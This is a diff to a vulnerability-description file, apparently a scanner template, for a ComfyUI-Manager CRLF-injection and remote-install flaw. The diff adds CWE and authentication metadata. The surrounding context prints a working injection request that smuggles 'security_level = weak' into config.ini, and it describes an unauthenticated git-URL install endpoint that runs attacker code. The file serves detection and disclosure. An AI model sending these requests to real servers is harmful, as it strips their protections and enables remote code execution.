@@ -16,7 +16,6 @@ info:
     - comfyui
     - comfyui-manager
   cve: CVE-2026-22777
-  cwe: CWE-93
   cvss:
     score: 7.5
     severity: high
@@ -45,6 +44,7 @@ info:
 vulnerabilities:
   - id: db_mode_crlf_injection
     name: "CRLF injection into config.ini via db_mode value"
+    cwe: CWE-93
     description: |
       The db_mode endpoint stores the value parameter in config.ini as-is. A URL-encoded
       carriage return (%0D) ends the db_mode line, so the rest of the value is read back
@@ -53,6 +53,8 @@ vulnerabilities:
     endpoint: /api/manager/db_mode
     method: GET
     param: value
+    location: query
+    auth_required: false
     request: |
       GET /api/manager/db_mode?value=cache%0Dsecurity_level%20=%20weak HTTP/1.1
       Host: {{Hostname}}
@@ -70,6 +72,7 @@ vulnerabilities:
       attacker-controlled repository runs that node's code on the server.
     endpoint: /api/customnode/install/git_url
     method: POST
+    auth_required: false
     request: |
       POST /api/customnode/install/git_url HTTP/1.1
       Host: {{Hostname}}
